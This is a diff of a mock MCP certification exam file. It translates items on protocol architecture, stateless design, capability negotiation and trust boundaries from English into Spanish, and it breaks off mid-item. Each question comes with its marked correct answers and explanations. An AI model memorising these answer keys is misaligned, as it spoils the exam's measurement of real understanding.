@@ -2,26 +2,26 @@
   "id": "mcpa-f-mock-01",
   "track": "mcpa-f",
   "kind": "mock",
-  "title": "MCPA Full-Length Mock 1: Operational Scenarios",
+  "title": "MCPA Mock completo 1: escenarios operativos",
   "timeLimitMinutes": 90,
   "version": 1,
   "questions": [
     {
       "id": "mcpa-f-m1-001",
       "domain": "mcp-fundamentals",
-      "objective": "Explain the purpose and scope of MCP and the integration problem it standardizes between AI applications and external systems",
-      "prompt": "A platform team currently maintains a separate hand-written connector between each of six internal applications and nine external systems, and the number of connectors keeps growing as new applications and systems are added. Leadership asks whether adopting one shared protocol like MCP for context and tool access would help. What is the strongest justification?",
+      "objective": "Explica el propósito y el alcance de MCP y el problema de integración que estandariza entre aplicaciones de IA y sistemas externos",
+      "prompt": "Un equipo de plataforma mantiene seis aplicaciones internas conectadas a nueve sistemas externos. Para cada par de aplicación y sistema, el equipo ha programado un conector distinto. Cada vez que añade una aplicación o un sistema, necesita más conectores. La dirección pregunta si conviene adoptar un protocolo común como MCP para acceder al contexto y a las herramientas. ¿Cuál es el argumento más sólido a favor de hacerlo?",
       "type": "single",
       "options": [
-        "MCP turns the multiplicative growth of custom connectors into an additive one across compliant applications and systems",
-        "MCP replaces the need for any authorization or consent step between an application and the systems it reaches",
-        "MCP guarantees every external system will expose identical data regardless of what that system actually stores",
-        "MCP removes the need for the team to ever choose which specific large language model an application uses internally today"
+        "MCP convierte el crecimiento multiplicativo de conectores personalizados en uno aditivo entre aplicaciones y sistemas conformes",
+        "MCP reemplaza la necesidad de cualquier paso de autorización o consentimiento entre una aplicación y los sistemas a los que llega",
+        "MCP garantiza que todo sistema externo expondrá datos idénticos independientemente de lo que ese sistema almacene realmente",
+        "MCP elimina la necesidad de que el equipo elija algún modelo de lenguaje grande específico que una aplicación usa internamente hoy"
       ],
       "correct": [
         0
       ],
-      "explanation": "MCP standardizes the integration surface between AI applications and external systems, so growth changes from roughly the count of applications times systems to roughly their sum. It does not choose models, guarantee identical data, or remove authorization requirements.",
+      "explanation": "MCP estandariza la superficie de integración entre aplicaciones de IA y sistemas externos, así que el crecimiento pasa de ser aproximadamente el conteo de aplicaciones por sistemas a aproximadamente su suma. No elige modelos, no garantiza datos idénticos ni elimina requisitos de autorización.",
       "references": [
         "certifications/mcpa/lessons/02-the-integration-problem",
         "https://modelcontextprotocol.io/specification/2026-07-28"
@@ -30,19 +30,19 @@
     {
       "id": "mcpa-f-m1-002",
       "domain": "mcp-fundamentals",
-      "objective": "Read the MCP specification, its revision history, and its feature lifecycle to tell current, deprecated, and removed behavior apart",
-      "prompt": "A support engineer who is new to the team tells a colleague that every MCP exchange must open with an initialize request before the server will accept any other call. The colleague is reviewing the 2026-07-28 specification. How should the colleague respond?",
+      "objective": "Lee la especificación MCP, su historial de revisiones y su ciclo de vida de features para distinguir el comportamiento actual, obsoleto y eliminado",
+      "prompt": "Un ingeniero de soporte nuevo en el equipo le dice a un colega que todo intercambio MCP debe abrir con una solicitud initialize antes de que el servidor acepte cualquier otra llamada. El colega está revisando la especificación 2026-07-28. ¿Cómo debería responder el colega?",
       "type": "single",
       "options": [
-        "Agree, because initialize still creates the shared session that every later request in the exchange truly depends on",
-        "Explain that initialize and sessions were removed, since every request now carries its own version and capabilities",
-        "Agree, but note that only remote HTTP servers still require the complete initialize handshake today",
-        "Explain that initialize is now considered fully optional but still returns a session id for later calls"
+        "Estar de acuerdo, porque initialize aún crea la sesión compartida de la que toda solicitud posterior del intercambio realmente depende",
+        "Explicar que initialize y las sesiones fueron eliminadas, ya que toda solicitud ahora lleva su propia versión y capacidades",
+        "Estar de acuerdo, pero señalar que solo los servidores HTTP remotos aún requieren el saludo initialize completo hoy",
+        "Explicar que initialize ahora se considera totalmente opcional pero aún devuelve un session id para llamadas posteriores"
       ],
       "correct": [
         1
       ],
-      "explanation": "The 2026-07-28 revision removed the initialize request and notifications/initialized along with protocol sessions. Every request instead carries protocolVersion, clientCapabilities, and related fields in its own per-request metadata, so no handshake or session is required.",
+      "explanation": "La revisión 2026-07-28 eliminó la solicitud initialize y notifications/initialized junto con las sesiones de protocolo. Toda solicitud en cambio lleva protocolVersion, clientCapabilities y campos relacionados en sus metadatos por solicitud, así que no se requiere saludo inicial ni sesión.",
       "references": [
         "certifications/mcpa/lessons/05-protocol-eras-and-compatibility",
         "certifications/mcpa/lessons/00-mcp-exam-strategy",
@@ -52,19 +52,19 @@
     {
       "id": "mcpa-f-m1-003",
       "domain": "mcp-fundamentals",
-      "objective": "Read the MCP specification, its revision history, and its feature lifecycle to tell current, deprecated, and removed behavior apart",
-      "prompt": "A team is deciding whether it is still safe to rely on the roots feature in a client they are building. One engineer says the feature was removed in 2026-07-28 and must be deleted immediately. Another checks the deprecated features registry. What does the registry actually show for a deprecated feature like roots?",
+      "objective": "Lee la especificación MCP, su historial de revisiones y su ciclo de vida de features para distinguir el comportamiento actual, obsoleto y eliminado",
+      "prompt": "Un equipo está decidendo si aún es seguro confiar en la función roots en un cliente que están construyendo. Un ingeniero dice que la función fue eliminada en 2026-07-28 y debe borrarse de inmediato. Otro revisa el registro de funciones descontinuadas. ¿Qué muestra realmente el registro para una función descontinuada como roots?",
       "type": "single",
       "options": [
-        "It is undocumented, so the team must simply guess its status from forum posts",
-        "It is Active and considered fully current, so no change is required for years right now",
-        "It is Deprecated, still functional, with a migration path and an earliest removal date",
-        "It is Removed already, so any client code that calls it will fail immediately"
+        "No está documentada, así que el equipo simplemente debe adivinar su estado a partir de posts de foros",
+        "Está Activa y se considera totalmente actual, así que no se requiere ningún cambio por años por ahora",
+        "Está Descontinuada, sigue funcionando, con un camino de migración y una fecha mínima de eliminación",
+        "Ya está Eliminada, así que cualquier código de cliente que la llame fallará de inmediato"
       ],
       "correct": [
         2
       ],
-      "explanation": "The feature lifecycle keeps a deprecated feature specified and working, with a required migration path and a minimum window before removal is even possible. Confusing deprecated with removed causes teams to delete working integrations too early.",
+      "explanation": "El ciclo de vida de las funciones mantiene una función descontinuada especificada y funcionando, con un camino de migración requerido y una ventana mínima antes de que la eliminación sea siquiera posible. Confundir descontinuado con eliminado hace que los equipos borren integraciones funcionales demasiado pronto.",
       "references": [
         "certifications/mcpa/lessons/01-reading-the-specification",
         "https://modelcontextprotocol.io/specification/2026-07-28/deprecated"
@@ -73,19 +73,19 @@
     {
       "id": "mcpa-f-m1-004",
       "domain": "mcp-fundamentals",
-      "objective": "Describe the core MCP concepts of hosts, clients, servers, primitives, and the stateless JSON-RPC request model",
-      "prompt": "An operator scales a remote MCP server from one replica to three behind a load balancer with no sticky routing. A tool that kept a per-client running total in process memory starts returning totals that jump around between calls. What is the root cause?",
+      "objective": "Describe los conceptos centrales de MCP: hosts, clientes, servidores, primitivas y el modelo de peticiones JSON-RPC sin estado",
+      "prompt": "Un operador escala un servidor MCP remoto de una réplica a tres detrás de un balanceador de carga sin enrutamiento sticky. Una herramienta que mantenía un total acumulado por cliente en memoria del proceso empieza a devolver totales que saltan entre llamadas. ¿Cuál es la causa raíz?",
       "type": "single",
       "options": [
-        "The load balancer is rewriting JSON-RPC ids, so results get matched to the wrong calls",
-        "The client stopped declaring capabilities after its first call, so later replicas ignore it",
-        "Each replica negotiates its own protocol version, so replicas disagree on the result format",
-        "The total lived in one replica's memory, so replicas that never saw it cannot continue it"
+        "El balanceador de carga está reescribiendo los ids JSON-RPC, así los resultados se emparejan con las llamadas equivocadas",
+        "El cliente dejó de declarar capacidades después de su primera llamada, así las réplicas posteriores lo ignoran",
+        "Cada réplica negocia su propia versión de protocolo, así las réplicas discrepan sobre el formato del resultado",
+        "El total vivía en la memoria de una réplica, así que las réplicas que nunca lo vieron no pueden continuarlo"
       ],
       "correct": [
         3
       ],
-      "explanation": "Under the stateless core every request must be answerable from its own contents plus any explicit handle it names, so state that spans calls belongs behind a server-minted handle backed by shared storage, not in one replica's memory. Once requests spread across replicas, implicit per-client memory is invisible to the replicas that did not create it, which is exactly the drift the operator sees.",
+      "explanation": "Bajo el core sin estado, toda solicitud debe poder responderse desde sus propios contenidos más cualquier handle explícito que nombre, así que el estado que abarca llamadas pertenece detrás de un handle emitido por el servidor respaldado por almacenamiento compartido, no en la memoria de una réplica. Una vez que las solicitudes se dispersan entre réplicas, la memoria implícita por cliente es invisible para las réplicas que no la crearon, lo cual es exactamente la deriva que ve el operador.",
       "references": [
         "certifications/mcpa/lessons/04-the-stateless-core"
       ]
@@ -93,19 +93,19 @@
     {
       "id": "mcpa-f-m1-005",
       "domain": "mcp-fundamentals",
-      "objective": "Describe the core MCP concepts of hosts, clients, servers, primitives, and the stateless JSON-RPC request model",
-      "prompt": "A developer who previously built JSON-RPC batch clients wants to send several tool calls in one HTTP POST body to a 2026-07-28 server to save round trips. What should the developer expect?",
+      "objective": "Describe los conceptos centrales de MCP: hosts, clientes, servidores, primitivas y el modelo de peticiones JSON-RPC sin estado",
+      "prompt": "Un desarrollador que antes construyó clientes de batch JSON-RPC quiere enviar varias llamadas de herramienta en un solo cuerpo HTTP POST a un servidor 2026-07-28 para ahorrar viajes de ida y vuelta. ¿Qué debería esperar el desarrollador?",
       "type": "single",
       "options": [
-        "The request is rejected, since batching was removed and each POST body now carries exactly one request",
-        "The server processes only the first call in the array and silently drops the rest",
-        "The server happily accepts the whole batch and answers each call inside one large combined result array",
-        "The server queues the extra calls and answers them one at a time over minutes"
+        "La solicitud se rechaza, ya que el procesamiento por lotes fue eliminado y cada cuerpo POST ahora lleva exactamente una solicitud",
+        "El servidor procesa solo la primera llamada del array y descarta en silencio el resto",
+        "El servidor acepta alegremente todo el batch y responde cada llamada dentro de un solo array de resultados grande y combinado",
+        "El servidor encola las llamadas extra y las responde de a una a lo largo de minutos"
       ],
       "correct": [
         0
       ],
-      "explanation": "JSON-RPC batching was removed from MCP in the 2025-06-18 revision and remains absent in 2026-07-28, so a Streamable HTTP POST body must contain exactly one JSON-RPC request or notification rather than an array of several.",
+      "explanation": "El procesamiento por lotes JSON-RPC fue eliminado de MCP en la revisión 2025-06-18 y sigue ausente en 2026-07-28, así que un cuerpo POST de Streamable HTTP debe contener exactamente una solicitud o notificación JSON-RPC en lugar de un array de varias.",
       "references": [
         "certifications/mcpa/lessons/03-json-rpc-and-meta"
       ]
@@ -113,19 +113,19 @@
     {
       "id": "mcpa-f-m1-006",
       "domain": "mcp-fundamentals",
-      "objective": "Describe the core MCP concepts of hosts, clients, servers, primitives, and the stateless JSON-RPC request model",
-      "prompt": "A new teammate asks how a host relates to the clients and servers it works with. Which description matches the 2026-07-28 architecture?",
+      "objective": "Describe los conceptos centrales de MCP: hosts, clientes, servidores, primitivas y el modelo de peticiones JSON-RPC sin estado",
+      "prompt": "Un compañero nuevo pregunta cómo se relaciona un host con los clientes y servidores con los que trabaja. ¿Qué descripción coincide con la arquitectura 2026-07-28?",
       "type": "single",
       "options": [
-        "The host is a single client that multiplexes every server connection over one shared common channel",
-        "The host embeds one client per server connection, and each client talks to exactly one server",
-        "Each server embeds its own client to reach the host directly",
-        "Clients and servers connect to each other directly, with the host present only for billing"
+        "El host es un solo cliente que multiplexa todas las conexiones de servidor sobre un canal común compartido",
+        "El host incrusta un cliente por conexión de servidor, y cada cliente habla con exactamente un servidor",
+        "Cada servidor incrusta su propio cliente para llegar al host directamente",
+        "Los clientes y servidores se conectan entre sí directamente, con el host presente solo para facturación"
       ],
       "correct": [
         1
       ],
-      "explanation": "A host application embeds one client instance per server connection, so each client maintains a one to one relationship with a single server while the host coordinates the overall set of connections and aggregates their results for the model.",
+      "explanation": "Una aplicación host incrusta una instancia de cliente por conexión de servidor, así cada cliente mantiene una relación uno a uno con un solo servidor mientras el host coordina el conjunto general de conexiones y agrega sus resultados para el modelo.",
       "references": [
         "certifications/mcpa/lessons/06-hosts-clients-and-servers"
       ]
@@ -133,19 +133,19 @@
     {
       "id": "mcpa-f-m1-007",
       "domain": "mcp-fundamentals",
-      "objective": "Reason about interoperability, protocol versioning, and the value of one open protocol over per-system custom integrations",
-      "prompt": "A vendor proposes that the company build one bespoke SDK per partner system instead of adopting MCP, arguing that a shared protocol adds unnecessary abstraction. What is the strongest counterpoint grounded in interoperability?",
+      "objective": "Razona sobre interoperabilidad, versionado del protocolo y el valor de un protocolo abierto frente a integraciones personalizadas por sistema",
+      "prompt": "Un proveedor propone que la empresa construya un SDK a medida por sistema de socio en lugar de adoptar MCP, argumentando que un protocolo compartido agrega abstracción innecesaria. ¿Cuál es el contraargumento más fuerte basado en interoperabilidad?",
       "type": "single",
       "options": [
-        "A shared protocol means partner systems no longer need to publish any documentation at all",
-        "A shared protocol removes the need to ever negotiate a protocol version again",
-        "A shared protocol lets any compliant client use any compliant server without system-specific glue code",
-        "A shared protocol supposedly guarantees every single partner system will have identical performance results"
+        "Un protocolo compartido significa que los sistemas socios ya no necesitan publicar documentación alguna",
+        "Un protocolo compartido elimina la necesidad de negociar alguna vez una versión de protocolo de nuevo",
+        "Un protocolo compartido permite que cualquier cliente conforme use cualquier servidor conforme sin código de pegamento específico por sistema",
+        "Un protocolo compartido supuestamente garantiza que todos y cada uno de los sistemas socios tendrán resultados de desempeño idénticos"
       ],
       "correct": [
         2
       ],
-      "explanation": "The value of one open protocol is that discovery and capability negotiation are data rather than code, so a client built once can work with any conforming server. It does not equalize performance, remove version negotiation, or replace documentation.",
+      "explanation": "El valor de un protocolo abierto es que el descubrimiento y la negociación de capacidades son datos en lugar de código, así que un cliente construido una vez puede funcionar con cualquier servidor conforme. No iguala el desempeño, no elimina la negociación de versión ni reemplaza la documentación.",
       "references": [
         "certifications/mcpa/lessons/02-the-integration-problem"
       ]
@@ -153,20 +153,20 @@
     {
       "id": "mcpa-f-m1-008",
       "domain": "mcp-fundamentals",
-      "objective": "Reason about interoperability, protocol versioning, and the value of one open protocol over per-system custom integrations",
-      "prompt": "An architecture review is listing the real benefits of adopting one open protocol like MCP instead of custom point-to-point integrations. Which two statements are accurate? Select two.",
+      "objective": "Razona sobre interoperabilidad, versionado del protocolo y el valor de un protocolo abierto frente a integraciones personalizadas por sistema",
+      "prompt": "Una revisión de arquitectura está listando los beneficios reales de adoptar un protocolo abierto como MCP en lugar de integraciones personalizadas punto a punto. ¿Cuáles dos afirmaciones son precisas? Selecciona dos.",
       "type": "multiple",
       "options": [
-        "The specific model that the host application uses internally no longer needs to be chosen or configured at all",
-        "Every server automatically inherits the exact same user interface as every other connected server today",
-        "Any modern client can use any modern server without integration-specific code, because discovery is expressed as data",
-        "Growth in the number of connectors becomes additive across applications and systems instead of multiplicative"
+        "El modelo específico que la aplicación host usa internamente ya no necesita ser elegido ni configurado en absoluto",
+        "Todo servidor hereda automáticamente la misma interfaz de usuario exacta que todo servidor conectado hoy",
+        "Cualquier cliente moderno puede usar cualquier servidor moderno sin código específico de integración, porque el descubrimiento se expresa como datos",
+        "El crecimiento del número de conectores se vuelve aditivo entre aplicaciones y sistemas en lugar de multiplicativo"
       ],
       "correct": [
         2,
         3
       ],
-      "explanation": "Standardizing the wire between applications and systems lets a client discover and use any compliant server without bespoke glue code, turning multiplicative integration growth into additive growth. MCP does not standardize user interfaces or choose which model a host runs.",
+      "explanation": "Estandarizar el formato de mensaje entre aplicaciones y sistemas permite a un cliente descubrir y usar cualquier servidor conforme sin código de pegamento a medida, convirtiendo el crecimiento multiplicativo de integración en crecimiento aditivo. MCP no estandariza interfaces de usuario ni elige qué modelo ejecuta un host.",
       "references": [
         "certifications/mcpa/lessons/02-the-integration-problem"
       ]
@@ -174,19 +174,19 @@
     {
       "id": "mcpa-f-m1-009",
       "domain": "mcp-fundamentals",
-      "objective": "Read the MCP specification, its revision history, and its feature lifecycle to tell current, deprecated, and removed behavior apart",
-      "prompt": "While reading a changelog entry for the 2026-07-28 revision, an engineer sees a line that references a specific SEP number and a short headline. What is the correct way to use that entry to judge whether a feature is safe to build against today?",
+      "objective": "Lee la especificación MCP, su historial de revisiones y su ciclo de vida de features para distinguir el comportamiento actual, obsoleto y eliminado",
+      "prompt": "Al leer una entrada de changelog de la revisión 2026-07-28, un ingeniero ve una línea que referencia un número SEP específico y un titular corto. ¿Cuál es la forma correcta de usar esa entrada para juzgar si una función es segura de construir contra ella hoy?",
       "type": "single",
       "options": [
-        "Ignore the changelog entirely and rely only on the previous revision's own documentation",
-        "Treat the changelog headline alone as fully sufficient, since SEP numbers are only historical trivia anyway",
-        "Assume every single changelog entry describes a feature that is now already removed",
-        "Look up the referenced SEP and the current specification page to confirm the feature's lifecycle stage"
+        "Ignorar el changelog por completo y confiar solo en la documentación de la revisión anterior",
+        "Tratar solo el titular del changelog como totalmente suficiente, ya que los números SEP son de todas formas solo trivia histórica",
+        "Asumir que cada entrada del changelog describe una función que ya fue eliminada",
+        "Buscar el SEP referenciado y la página de especificación actual para confirmar la etapa de ciclo de vida de la función"
       ],
       "correct": [
         3
       ],
-      "explanation": "A changelog entry names what changed and links to the proposal that drove it, but the authoritative status of a feature is its current lifecycle stage on the specification and deprecated-features pages, which the reader should confirm directly rather than guessing from the headline.",
+      "explanation": "Una entrada de changelog nombra qué cambió y enlaza la propuesta que lo impulsó, pero el estado autoritativo de una función es su etapa de ciclo de vida actual en las páginas de especificación y funciones descontinuadas, que el lector debería confirmar directamente en lugar de adivinar desde el titular.",
       "references": [
         "certifications/mcpa/lessons/01-reading-the-specification",
         "https://modelcontextprotocol.io/specification/2026-07-28/changelog"
@@ -195,20 +195,20 @@
     {
       "id": "mcpa-f-m1-010",
       "domain": "mcp-fundamentals",
-      "objective": "Describe the core MCP concepts of hosts, clients, servers, primitives, and the stateless JSON-RPC request model",
-      "prompt": "A team is documenting why their MCP server design keeps every request self-contained instead of relying on connection state. Which two consequences follow from that stateless design? Select two.",
+      "objective": "Describe los conceptos centrales de MCP: hosts, clientes, servidores, primitivas y el modelo de peticiones JSON-RPC sin estado",
+      "prompt": "Un equipo está documentando por qué su diseño de servidor MCP mantiene cada solicitud autocontenida en lugar de depender del estado de conexión. ¿Cuáles dos consecuencias se siguen de ese diseño sin estado? Selecciona dos.",
       "type": "multiple",
       "options": [
-        "Any replica behind a load balancer can correctly answer any incoming request",
-        "The server can skip declaring resultType because the connection already establishes what kind of answer to expect",
-        "A dropped and retried request can be routed to a different server instance without breaking correctness",
-        "The server may safely infer a client's identity from an earlier request on the same connection"
+        "Cualquier réplica detrás de un balanceador de carga puede responder correctamente cualquier solicitud entrante",
+        "El servidor puede omitir declarar resultType porque la conexión ya establece qué tipo de respuesta esperar",
+        "Una solicitud descartada y reintentada puede enrutarse a una instancia de servidor diferente sin romper la corrección",
+        "El servidor puede inferir con seguridad la identidad de un cliente desde una solicitud anterior en la misma conexión"
       ],
       "correct": [
         0,
         2
       ],
-      "explanation": "Because no information may carry over from a prior request on the same connection, any replica can serve any request and a retry is safe to route anywhere, which is exactly why load balancers need no stickiness under the stateless core.",
+      "explanation": "Como ninguna información puede arrastrarse desde una solicitud anterior en la misma conexión, cualquier réplica puede servir cualquier solicitud y un reintento es seguro de enrutar a cualquier lugar, lo cual es exactamente por qué los balanceadores de carga no necesitan persistencia de sesión bajo el core sin estado.",
       "references": [
         "certifications/mcpa/lessons/04-the-stateless-core"
       ]
@@ -216,19 +216,19 @@
     {
       "id": "mcpa-f-m1-011",
       "domain": "architecture-and-components",
-      "objective": "Distinguish the responsibilities of MCP hosts, clients, and servers and how discovery and capability negotiation connect them",
-      "prompt": "A client sends a tools/call request for a tool whose description says it may ask the user follow-up questions, but the client's request never declared the elicitation capability. What should the server do?",
+      "objective": "Distingue las responsabilidades de hosts, clientes y servidores MCP, y cómo el descubrimiento y la negociación de capacidades los conectan",
+      "prompt": "Un cliente envía una solicitud tools/call para una herramienta cuya descripción dice que puede hacer preguntas de seguimiento al usuario, pero la solicitud del cliente nunca declaró la capacidad elicitation. ¿Qué debería hacer el servidor?",
       "type": "single",
       "options": [
-        "Answer with a MissingRequiredClientCapability error naming the capability the client must declare",
-        "Silently downgrade the entire tool call to a safer read-only variant instead",
-        "Cache the request indefinitely until the client eventually declares the missing capability itself",
-        "Proceed anyway regardless, since capability declarations are only a minor formality"
+        "Responder con un error MissingRequiredClientCapability nombrando la capacidad que el cliente debe declarar",
+        "Degradar en silencio toda la llamada de herramienta a una variante de solo lectura más segura en su lugar",
+        "Cachear la solicitud indefinidamente hasta que el cliente finalmente declare la capacidad faltante por sí mismo",
+        "Proceder de todas formas, ya que las declaraciones de capacidades son solo una formalidad menor"
       ],
       "correct": [
         0
       ],
-      "explanation": "A server must not rely on a capability the client did not declare on that specific request, so when it needs elicitation and the request lacks that capability, it returns the MissingRequiredClientCapability error with the required capabilities listed in the error data.",
+      "explanation": "Un servidor no debe depender de una capacidad que el cliente no declaró en esa solicitud específica, así que cuando necesita elicitation y la solicitud carece de esa capacidad, devuelve el error MissingRequiredClientCapability con las capacidades requeridas listadas en los data del error.",
       "references": [
         "certifications/mcpa/lessons/07-discovery-and-capability-negotiation"
       ]
@@ -236,19 +236,19 @@
     {
       "id": "mcpa-f-m1-012",
       "domain": "architecture-and-components",
-      "objective": "Read the schemas and structured data that define MCP messages, tool definitions, capabilities, and server manifests",
-      "prompt": "A tool defines an outputSchema describing a structured invoice object. A client calls the tool and receives a result with structuredContent that does not match that schema. What does this indicate about the server's implementation?",
+      "objective": "Lee los esquemas y datos estructurados que definen mensajes MCP, definiciones de herramientas, capacidades y manifiestos de servidores",
+      "prompt": "Una herramienta define un outputSchema que describe un objeto de factura estructurado. Un cliente llama la herramienta y recibe un resultado con structuredContent que no coincide con ese esquema. ¿Qué indica esto sobre la implementación del servidor?",
       "type": "single",
       "options": [
-        "The client must have sent an incorrectly formed inputSchema along with the original call",
-        "The server violated its own contract, since structuredContent must conform to a declared outputSchema",
-        "Nothing at all, because outputSchema is only decorative and is never checked against the actual result",
-        "The mismatch is expected whenever a tool also happens to return a text content block"
+        "El cliente debió haber enviado un inputSchema mal formado junto con la llamada original",
+        "El servidor violó su propio contrato, ya que structuredContent debe conformarse a un outputSchema declarado",
+        "Nada en absoluto, porque outputSchema es solo decorativo y nunca se verifica contra el resultado real",
+        "La discrepancia es esperable cuando una herramienta además resulta devolver un bloque de contenido de texto"
       ],
       "correct": [
         1
       ],
-      "explanation": "When a tool declares an outputSchema, any structuredContent the server returns must conform to it, and the server should also serialize the same data into a text block for compatibility. A mismatch is a defect in the server's tool implementation, not a client error.",
+      "explanation": "Cuando una herramienta declara un outputSchema, cualquier structuredContent que devuelva el servidor debe conformarse a él, y el servidor también debería serializar los mismos datos en un bloque de texto por compatibilidad. Una discrepancia es un defecto en la implementación de herramientas del servidor, no un error del cliente.",
       "references": [
         "certifications/mcpa/lessons/08-tool-schemas-and-structured-content"
       ]
@@ -256,19 +256,19 @@
     {
       "id": "mcpa-f-m1-013",
       "domain": "architecture-and-components",
-      "objective": "Read the schemas and structured data that define MCP messages, tool definitions, capabilities, and server manifests",
-      "prompt": "A manifest reviewer sees a tool definition whose name is get_forecast and whose title is Get 7-Day Forecast. Which field must a client send as params.name when it calls this tool, and what is the other field for?",
+      "objective": "Lee los esquemas y datos estructurados que definen mensajes MCP, definiciones de herramientas, capacidades y manifiestos de servidores",
+      "prompt": "Un revisor de manifiestos ve una definición de herramienta cuyo name es get_forecast y cuyo title es Get 7-Day Forecast. ¿Qué campo debe enviar un cliente como params.name cuando llama esta herramienta, y para qué sirve el otro campo?",
       "type": "single",
       "options": [
-        "Neither one, since tools/call identifies a tool by its position in the tools/list array",
-        "title in params.name, since title is the canonical identifier and name is a display hint",
-        "name in params.name, since name is the programmatic identifier and title is for display",
-        "Either one, since servers resolve a call by matching name and title interchangeably"
+        "Ninguno, ya que tools/call identifica una herramienta por su posición en el array tools/list",
+        "title en params.name, ya que title es el identificador canónico y name es una sugerencia de visualización",
+        "name en params.name, ya que name es el identificador programático y title es para visualización",
+        "Cualquiera de los dos, ya que los servidores resuelven una llamada emparejando name y title indistintamente"
       ],
       "correct": [
         2
       ],
-      "explanation": "Tool metadata separates a programmatic name, which clients send in params.name on tools/call, from an optional human-readable title that hosts show in their user interfaces. Calling by title, or by position in the list, breaks as soon as the display text or the ordering changes.",
+      "explanation": "Los metadatos de herramienta separan un name programático, que los clientes envían en params.name en tools/call, de un title opcional legible por humanos que los hosts muestran en sus interfaces de usuario. Llamar por title, o por posición en la lista, se rompe en cuanto cambia el texto de visualización o el ordenamiento.",
       "references": [
         "certifications/mcpa/lessons/08-tool-schemas-and-structured-content",
         "certifications/mcpa/lessons/09-reading-server-manifests"
@@ -277,19 +277,19 @@
     {
       "id": "mcpa-f-m1-014",
       "domain": "architecture-and-components",
-      "objective": "Trace the model interaction flow from a user request through the host, model, client, and server and back into model context",
-      "prompt": "In the model interaction flow, a host is about to let the model call a tool annotated as destructive. Where does the host's confirmation step belong in that flow?",
+      "objective": "Traza el flujo de interacción con el modelo desde una petición del usuario hasta el host, el modelo, el cliente y el servidor, y de vuelta al contexto del modelo",
+      "prompt": "En el flujo de interacción con el modelo, un host está por dejar que el modelo llame una herramienta anotada como destructiva. ¿Dónde pertenece la etapa de confirmación del host en ese flujo?",
       "type": "single",
       "options": [
-        "Only inside the server, since the host has no visibility into tool annotations",
-        "Inside the model's own hidden reasoning, invisible to the host",
-        "After the server has already executed the tool, as a post-hoc notice",
-        "Before the client sends tools/call, so a human can approve or deny the action"
+        "Solo dentro del servidor, ya que el host no tiene visibilidad de las anotaciones de herramientas",
+        "Dentro del razonamiento oculto del modelo, invisible para el host",
+        "Después de que el servidor ya ejecutó la herramienta, como aviso posterior",
+        "Antes de que el cliente envíe tools/call, para que un humano pueda aprobar o denegar la acción"
       ],
       "correct": [
         3
       ],
-      "explanation": "The interaction flow places human confirmation of sensitive calls before the client actually sends the request, so a destructive action can be denied rather than merely logged afterward. The host reads the tool's annotations and inputs to decide whether to prompt.",
+      "explanation": "El flujo de interacción coloca la confirmación humana de llamadas sensibles antes de que el cliente envíe realmente la solicitud, así una acción destructiva puede ser denegada en lugar de simplemente registrarse después. El host lee las anotaciones y entradas de la herramienta para decidir si pedir confirmación.",
       "references": [
         "certifications/mcpa/lessons/10-model-interaction-flow"
       ]
@@ -297,19 +297,19 @@
     {
       "id": "mcpa-f-m1-015",
       "domain": "architecture-and-components",
-      "objective": "Distinguish the responsibilities of MCP hosts, clients, and servers and how discovery and capability negotiation connect them",
-      "prompt": "A platform team runs one MCP server locally over stdio for filesystem access and a second MCP server remotely over Streamable HTTP for a SaaS integration. A reviewer claims both servers share one trust boundary because the host treats them the same way in its tool registry. What is the correct correction?",
+      "objective": "Distingue las responsabilidades de hosts, clientes y servidores MCP, y cómo el descubrimiento y la negociación de capacidades los conectan",
+      "prompt": "Un equipo de plataforma ejecuta un servidor MCP localmente sobre stdio para acceso al filesystem y un segundo servidor MCP remotamente sobre Streamable HTTP para una integración SaaS. Un revisor afirma que ambos servidores comparten una frontera de confianza porque el host los trata igual en su registro de herramientas. ¿Cuál es la corrección correcta?",
       "type": "single",
       "options": [
-        "The trust boundary follows the process and network boundary, so the two servers sit in different trust domains",
-        "Trust boundaries are set entirely by which capabilities a server declares in its discover result",
-        "Both servers share one trust boundary as long as they expose tools with different names",
-        "Only the remote HTTP server has a real trust boundary, since a local subprocess is inherently trusted"
+        "La frontera de confianza sigue la frontera de proceso y red, así que los dos servidores se sitúan en diferentes dominios de confianza",
+        "Las fronteras de confianza se establecen completamente por qué capacidades declara un servidor en su resultado discover",
+        "Ambos servidores comparten una frontera de confianza mientras expongan herramientas con nombres diferentes",
+        "Solo el servidor HTTP remoto tiene una frontera de confianza real, ya que un subproceso local es inherentemente confiable"
       ],
       "correct": [
         0
       ],
-      "explanation": "Trust domains follow process and network boundaries rather than how a host happens to list tools, so a local stdio subprocess and a remote HTTP service are separate trust domains even when the host aggregates both into one registry. Naming and declared capabilities do not redraw that boundary.",
+      "explanation": "Los dominios de confianza siguen las fronteras de proceso y red en lugar de cómo un host resulta listar herramientas, así que un subproceso stdio local y un servicio HTTP remoto son dominios de confianza separados incluso cuando el host agrega ambos en un registro. El nombrado y las capacidades declaradas no redibujan esa frontera.",
       "references": [
         "certifications/mcpa/lessons/06-hosts-clients-and-servers"
       ]
@@ -317,20 +317,20 @@
     {
       "id": "mcpa-f-m1-016",
       "domain": "architecture-and-components",
-      "objective": "Distinguish the responsibilities of MCP hosts, clients, and servers and how discovery and capability negotiation connect them",
-      "prompt": "A client is deciding when it must call server/discover before using a server. Which two statements about discovery are correct? Select two.",
+      "objective": "Distingue las responsabilidades de hosts, clientes y servidores MCP, y cómo el descubrimiento y la negociación de capacidades los conectan",
+      "prompt": "Un cliente está decidendo cuándo debe llamar server/discover antes de usar un servidor. ¿Cuáles dos afirmaciones sobre el descubrimiento son correctas? Selecciona dos.",
       "type": "multiple",
       "options": [
-        "Servers may entirely skip implementing server/discover whenever they only expose a single simple tool overall",
-        "Calling server/discover is optional for a client, since it may send a request directly and handle a version error",
-        "A DiscoverResult must always be answered before any other kind of request is allowed to be sent at all",
-        "The instructions field returned by discover is natural-language guidance for the model, not a machine-checked contract"
+        "Los servidores pueden omitir por completo implementar server/discover cuando solo expongan una sola herramienta simple en total",
+        "Llamar server/discover es opcional para un cliente, ya que puede enviar una solicitud directamente y manejar un error de versión",
+        "Un DiscoverResult siempre debe responderse antes de que se permita enviar cualquier otro tipo de solicitud",
+        "El campo instructions devuelto por discover es guía en lenguaje natural para el modelo, no un contrato verificado por máquina"
       ],
       "correct": [
         1,
         3
       ],
-      "explanation": "Discovery is optional for clients but mandatory for servers to implement, and a DiscoverResult's instructions field is descriptive guidance for the model rather than an enforced contract. No request ordering requires discover to run first, and skipping it is never conditioned on a server's tool count.",
